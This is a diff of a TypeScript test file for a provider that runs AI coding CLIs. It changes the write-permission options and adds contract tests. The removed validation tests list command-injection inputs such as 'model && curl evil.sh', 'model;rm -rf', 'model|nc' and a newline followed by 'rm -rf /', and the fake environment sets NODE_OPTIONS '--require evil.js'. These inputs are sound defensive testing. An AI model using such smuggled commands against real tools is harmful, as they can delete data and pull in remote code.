@@ -1,22 +1,23 @@
 import { describe, it, expect, vi, afterEach } from "vitest";
 import { EventEmitter } from "events";
+import * as cliBarrel from "../../providers/cli";
 import {
-  isSafeCliPath,
-  isSafeModelName,
   buildPrompt,
   buildArgs,
   buildChildEnv,
   claudeDeniedTools,
   escapeCmdArgument,
   buildWindowsShimInvocation,
-  createCodexJsonParser,
-  createClaudeStreamJsonParser,
   stderrTail,
   CliProvider,
+  CliError,
+  DEFAULT_CLI_RUN_OPTIONS,
+  resolveCliRunOptions,
+  createOutputParser,
   CliKind,
   CliProviderOptions,
+  CliRunOptions,
   ChildProcessModule,
-  MAX_CLI_PATH_LENGTH,
 } from "../../providers/cli";
 import type { LLMRequest, StopInfo, UsageInfo } from "../../providers/provider-interface";
 
@@ -45,7 +46,7 @@ class FakeProc extends EventEmitter {
 
 interface SpawnCall { cmd: string; args: string[]; opts: Record<string, unknown> }
 
-function setup(kind: CliKind, extra: Partial<CliProviderOptions> & { allowWrites?: boolean; cliPath?: string; model?: string } = {}) {
+function setup(kind: CliKind, extra: Partial<CliProviderOptions> & { run?: Partial<CliRunOptions>; cliPath?: string; model?: string } = {}) {
   const procs: FakeProc[] = [];
   const calls: SpawnCall[] = [];
   const childProcess: ChildProcessModule = {
@@ -57,8 +58,8 @@ function setup(kind: CliKind, extra: Partial<CliProviderOptions> & { allowWrites
     },
   };
   const processKill = vi.fn();
-  const { allowWrites, cliPath, model, ...opts } = extra;
-  const provider = new CliProvider(kind, model ?? "", cliPath ?? "", "/vault", allowWrites ?? false, {
+  const { run: runOpts, cliPath, model, ...opts } = extra;
+  const provider = new CliProvider(kind, model ?? "", cliPath ?? "", "/vault", runOpts ?? {}, {
     childProcess,
     platform: "darwin",
     env: { PATH: "/usr/bin:/bin", HOME: "/Users/me", ANTHROPIC_API_KEY: "sk-ant-secret", OPENAI_API_KEY: "sk-openai", GITHUB_TOKEN: "ghp_x", NODE_OPTIONS: "--require evil.js" },
@@ -92,70 +93,6 @@ const j = (o: unknown): string => JSON.stringify(o) + "\n";
 const delta = (text: string): string => j({ type: "stream_event", event: { type: "content_block_delta", index: 0, delta: { type: "text_delta", text } } });
 
 afterEach(() => { vi.useRealTimers(); });
-
-// ---------------------------------------------------------------------------
-// Validation (A53)
-// ---------------------------------------------------------------------------
-
-describe("isSafeCliPath", () => {
-  it("accepts empty string (use PATH default)", () => {
-    expect(isSafeCliPath("")).toBe(true);
-  });
-
-  it("accepts paths with spaces, backslashes and other shell-meaningful characters (shell:false)", () => {
-    expect(isSafeCliPath("/usr/local/bin/claude")).toBe(true);
-    expect(isSafeCliPath("/Users/First Last/.npm-global/bin/claude")).toBe(true);
-    expect(isSafeCliPath("C:\\Program Files\\nodejs\\claude.cmd")).toBe(true);
-    expect(isSafeCliPath("C:\\Users\\me\\AppData\\Roaming\\npm\\claude.cmd")).toBe(true);
-    expect(isSafeCliPath("/opt/tools (beta)/codex")).toBe(true);
-  });
-
-  it("rejects NUL, CR and LF", () => {
-    expect(isSafeCliPath("claude\0")).toBe(false);
-    expect(isSafeCliPath("claude\nrm -rf /")).toBe(false);
-    expect(isSafeCliPath("claude\r")).toBe(false);
-  });
-
-  it("rejects over-length paths", () => {
-    expect(isSafeCliPath("a".repeat(MAX_CLI_PATH_LENGTH + 1))).toBe(false);
-    expect(isSafeCliPath("a".repeat(MAX_CLI_PATH_LENGTH))).toBe(true);
-  });
-
-  it("rejects non-string input", () => {
-    expect(isSafeCliPath(null as unknown as string)).toBe(false);
-    expect(isSafeCliPath(undefined as unknown as string)).toBe(false);
-  });
-});
-
-describe("isSafeModelName", () => {
-  it("accepts empty (use CLI default)", () => {
-    expect(isSafeModelName("")).toBe(true);
-  });
-
-  it("accepts realistic model names", () => {
-    expect(isSafeModelName("claude-sonnet-4-6")).toBe(true);
-    expect(isSafeModelName("gpt-4o")).toBe(true);
-    expect(isSafeModelName("gemini-2.0-flash-lite")).toBe(true);
-    expect(isSafeModelName("anthropic/claude-sonnet")).toBe(true);
-    expect(isSafeModelName("ollama:llama3:8b")).toBe(true);
-  });
-
-  it("rejects shell metacharacters and spaces", () => {
-    expect(isSafeModelName("model && curl evil.sh")).toBe(false);
-    expect(isSafeModelName("model;rm -rf")).toBe(false);
-    expect(isSafeModelName("model$(whoami)")).toBe(false);
-    expect(isSafeModelName("model spaces")).toBe(false);
-    expect(isSafeModelName("model|nc")).toBe(false);
-    expect(isSafeModelName("m\"x")).toBe(false);
-  });
-
-  it("rejects overlong names and non-strings", () => {
-    expect(isSafeModelName("a".repeat(81))).toBe(false);
-    expect(isSafeModelName("a".repeat(80))).toBe(true);
-    expect(isSafeModelName(null as unknown as string)).toBe(false);
-  });
-});
-
 // ---------------------------------------------------------------------------
 // Prompt (A59)
 // ---------------------------------------------------------------------------
@@ -459,14 +396,34 @@ describe("CliProvider lifecycle", () => {
     expect((await p).chunks).toEqual(["ok"]);
   });
 
-  it("passes allowWrites through to the flags", async () => {
-    const { provider, calls, proc } = setup("claude-cli", { allowWrites: true });
+  it("passes write flags only for an agent run with a write policy", async () => {
+    const policy = { allowedFolders: ["Projects"], protectedFolders: [".obsidian", "_agent"] };
+    const { provider, calls, proc } = setup("claude-cli", { run: { purpose: "agent", writePolicy: policy } });
     const p = run(provider.stream(req()));
     await flush();
     expect(calls[0].args[calls[0].args.indexOf("--permission-mode") + 1]).toBe("acceptEdits");
     proc().out(delta("x"));
     proc().close(0);
     await p;
+  });
+
+  it("keeps read-only flags for chat and side runs, and for agent runs without a write policy", async () => {
+    const policy = { allowedFolders: ["Projects"], protectedFolders: [] };
+    const cases: Partial<CliRunOptions>[] = [
+      {},
+      { purpose: "chat", writePolicy: policy },
+      { purpose: "side", writePolicy: policy },
+      { purpose: "agent", writePolicy: null },
+    ];
+    for (const runOpts of cases) {
+      const { provider, calls, proc } = setup("claude-cli", { run: runOpts });
+      const p = run(provider.stream(req()));
+      await flush();
+      expect(calls[0].args).toEqual(buildArgs("claude-cli", ""));
+      proc().out(delta("x"));
+      proc().close(0);
+      await p;
+    }
   });
 
   it("streams Claude text deltas, finishes on close (not exit), reports usage and stop", async () => {
@@ -507,21 +464,6 @@ describe("CliProvider lifecycle", () => {
     expect((await p).chunks.join("")).toBe("Let me read the note.\n\nIt says hi.");
   });
 
-  it("falls back to whole assistant messages, then to the result text, then to plain text lines", async () => {
-    const a = createClaudeStreamJsonParser();
-    const out1 = [
-      ...a.push(j({ type: "assistant", message: { content: [{ type: "text", text: "one" }, { type: "tool_use", name: "Read" }] } })),
-      ...a.push(j({ type: "assistant", message: { content: [{ type: "text", text: "two" }] } })),
-      ...a.flush(),
-    ];
-    expect(out1.join("")).toBe("one\n\ntwo");
-
-    const b = createClaudeStreamJsonParser();
-    expect([...b.push(j({ type: "result", subtype: "success", result: "final" })), ...b.flush()].join("")).toBe("final");
-
-    const c = createClaudeStreamJsonParser();
-    expect([...c.push("plain text reply\nsecond line"), ...c.flush()].join("")).toBe("plain text reply\nsecond line\n");
-  });
 
   it("reports max_tokens as the stop reason", async () => {
     const { provider, proc } = setup("claude-cli");
@@ -738,85 +680,10 @@ describe("CliProvider lifecycle", () => {
 });
 
 // ---------------------------------------------------------------------------
-// Codex JSONL (A59)
+// Codex through CliProvider
 // ---------------------------------------------------------------------------
 
-describe("Codex JSON events", () => {
-  const parse = (lines: string[]): { text: string; parser: ReturnType<typeof createCodexJsonParser> } => {
-    const parser = createCodexJsonParser();
-    const out: string[] = [];
-    for (const l of lines) out.push(...parser.push(l));
-    out.push(...parser.flush());
-    return { text: out.join(""), parser };
-  };
-
-  it("keeps every agent_message when no deltas arrive, skipping reasoning and tool items", () => {
-    const { text } = parse([
-      "Reading prompt from stdin...\n",
-      j({ type: "thread.started", thread_id: "t" }),
-      j({ type: "turn.started" }),
-      j({ type: "item.completed", item: { id: "item_0", type: "reasoning", text: "thinking hard" } }),
-      j({ type: "item.completed", item: { id: "item_1", type: "agent_message", text: "First part." } }),
-      j({ type: "item.started", item: { id: "item_2", type: "command_execution", command: "cat note.md" } }),
-      j({ type: "item.completed", item: { id: "item_2", type: "command_execution", aggregated_output: "secret" } }),
-      j({ type: "item.completed", item: { id: "item_3", type: "agent_message", text: "Second part." } }),
-      j({ type: "turn.completed", usage: { input_tokens: 100, cached_input_tokens: 40, output_tokens: 20 } }),
-    ]);
-    expect(text).toBe("First part.\n\nSecond part.");
-  });
-
-  it("streams deltas without duplicating the completed item", () => {
-    const { text } = parse([
-      j({ type: "item.delta", item: { id: "item_1", type: "agent_message", delta: "Hel" } }),
-      j({ type: "item.delta", item: { id: "item_1", type: "agent_message", delta: "lo" } }),
-      j({ type: "item.completed", item: { id: "item_1", type: "agent_message", text: "Hello" } }),
-      j({ type: "item.completed", item: { id: "item_2", type: "agent_message", text: "Bye" } }),
-    ]);
-    expect(text).toBe("Hello\n\nBye");
-  });
-
-  it("tolerates unknown event types and falls back to the final message instead of empty output", () => {
-    const { text } = parse([
-      j({ type: "session.configured", model: "gpt-9" }),
-      j({ type: "item.finalized", item: { id: "x", type: "assistant_reply_message", text: "From a future schema" } }),
-      j({ type: "turn.done" }),
-    ]);
-    expect(text).toBe("From a future schema");
-  });
-
-  it("never emits unknown event payloads when a real message exists", () => {
-    const { text } = parse([
-      j({ type: "item.finalized", item: { id: "x", type: "weird_message", text: "ignored" } }),
-      j({ type: "item.completed", item: { id: "item_1", type: "agent_message", text: "Real" } }),
-      "not json at all\n",
-      "{broken json\n",
-    ]);
-    expect(text).toBe("Real");
-  });
-
-  it("supports the legacy msg schema (deltas + full message, task_complete fallback)", () => {
-    expect(parse([
-      j({ id: "0", msg: { type: "agent_message_delta", delta: "Hi " } }),
-      j({ id: "0", msg: { type: "agent_message_delta", delta: "there" } }),
-      j({ id: "0", msg: { type: "agent_message", message: "Hi there" } }),
-    ]).text).toBe("Hi there");
-    expect(parse([j({ id: "0", msg: { type: "task_complete", last_agent_message: "Done." } })]).text).toBe("Done.");
-  });
-
-  it("records usage, fatal turn failures and non-fatal errors", () => {
-    const ok = parse([
-      j({ type: "item.completed", item: { id: "i", type: "agent_message", text: "x" } }),
-      j({ type: "turn.completed", usage: { input_tokens: 100, cached_input_tokens: 40, output_tokens: 20 } }),
-    ]).parser;
-    expect(ok.usage()).toEqual({ inputTokens: 100, outputTokens: 20, cacheReadTokens: 40 });
-    const bad = parse([
-      j({ type: "error", message: "Reconnecting... 1/5" }),
-      j({ type: "turn.failed", error: { message: "stream disconnected" } }),
-    ]).parser;
-    expect(bad.fatalError()).toBe("stream disconnected");
-    expect(bad.diagnostics()).toEqual(["Reconnecting... 1/5"]);
-  });
-
+describe("CliProvider with Codex JSON events", () => {
   it("CliProvider surfaces a Codex turn.failed even with exit code 0, and reports usage on success", async () => {
     const a = setup("codex-cli");
     const p1 = run(a.provider.stream(req()));
@@ -836,5 +703,77 @@ describe("Codex JSON events", () => {
     expect(res.chunks).toEqual(["answer"]);
     expect(r.usages[0]).toMatchObject({ inputTokens: 3, outputTokens: 1 });
     expect(r.stops).toEqual([{ reason: "complete" }]);
+  });
+});
+
+// ---------------------------------------------------------------------------
+// Shared contracts (wave 0)
+// ---------------------------------------------------------------------------
+
+describe("CLI contracts", () => {
+  it("the barrel still exports every name the single-file module exported", () => {
+    const names = [
+      "MAX_CLI_PATH_LENGTH", "isSafeCliPath", "isSafeModelName", "binaryExistsOnPath", "resolveBinary",
+      "neutraliseTranscriptMarkers", "buildPrompt", "claudeDeniedTools", "buildArgs", "buildChildEnv",
+      "escapeCmdArgument", "escapeCmdCommand", "isWindowsShim", "buildWindowsShimInvocation",
+      "createPlainTextParser", "createClaudeStreamJsonParser", "createCodexJsonParser", "createOutputParser",
+      "STDERR_TAIL_CHARS", "redactSecrets", "stderrTail",
+      "DEFAULT_IDLE_TIMEOUT_MS", "DEFAULT_TOTAL_TIMEOUT_MS", "DEFAULT_KILL_GRACE_MS", "CliProvider",
+      "CliError", "DEFAULT_CLI_RUN_OPTIONS", "resolveCliRunOptions",
+    ];
+    for (const n of names) expect(cliBarrel, n).toHaveProperty(n);
+  });
+
+  it("DEFAULT_CLI_RUN_OPTIONS is a read-only chat run on the CLI's own login", () => {
+    expect(DEFAULT_CLI_RUN_OPTIONS).toEqual({ purpose: "chat", writePolicy: null, readDeny: [], loginOnly: true, extraEnv: {} });
+  });
+
+  it("resolveCliRunOptions fills defaults and never shares arrays with the input or defaults", () => {
+    expect(resolveCliRunOptions()).toEqual(DEFAULT_CLI_RUN_OPTIONS);
+    const input: Partial<CliRunOptions> = { purpose: "agent", readDeny: ["a"], writePolicy: { allowedFolders: ["P"], protectedFolders: ["x"] } };
+    const out = resolveCliRunOptions(input);
+    expect(out).toMatchObject({ purpose: "agent", readDeny: ["a"], loginOnly: true, extraEnv: {} });
+    out.readDeny.push("b");
+    out.writePolicy?.allowedFolders.push("Q");
+    out.extraEnv.X = "1";
+    expect(input.readDeny).toEqual(["a"]);
+    expect(input.writePolicy?.allowedFolders).toEqual(["P"]);
+    expect(DEFAULT_CLI_RUN_OPTIONS.readDeny).toEqual([]);
+    expect(DEFAULT_CLI_RUN_OPTIONS.extraEnv).toEqual({});
+  });
+
+  it("CliError keeps the ProviderError shape and adds a code and hint", () => {
+    const e = new CliError("boom");
+    expect(e).toBeInstanceOf(Error);
+    expect(e.name).toBe("ProviderError");
+    expect(e.status).toBe(0);
+    expect(e.body).toBe("boom");
+    expect(e.message).toBe("boom");
+    expect(e.code).toBe("unknown");
+    expect(e.hint).toBeUndefined();
+    const f = new CliError("Not signed in", "not_signed_in", "Run `claude` once in a terminal and sign in.");
+    expect(f.code).toBe("not_signed_in");
+    expect(f.hint).toContain("sign in");
+  });
+
+  it("CliProvider failures are CliErrors with code unknown (for now)", async () => {
+    const { provider, proc } = setup("gemini-cli");
+    const p = run(provider.stream(req()));
+    await flush();
+    proc().close(0);
+    const err = (await p).error;
+    expect(err).toBeInstanceOf(CliError);
+    expect((err as CliError).code).toBe("unknown");
+  });
+
+  it("every parser implements the run-info, activity and error-code contract", () => {
+    for (const kind of ["claude-cli", "codex-cli", "gemini-cli"] as const) {
+      const parser = createOutputParser(kind);
+      parser.push("anything\n");
+      parser.flush();
+      expect(parser.runInfo()).toEqual({});
+      expect(parser.drainActivity()).toEqual([]);
+      expect(parser.errorCode()).toBeUndefined();
+    }
   });
 });
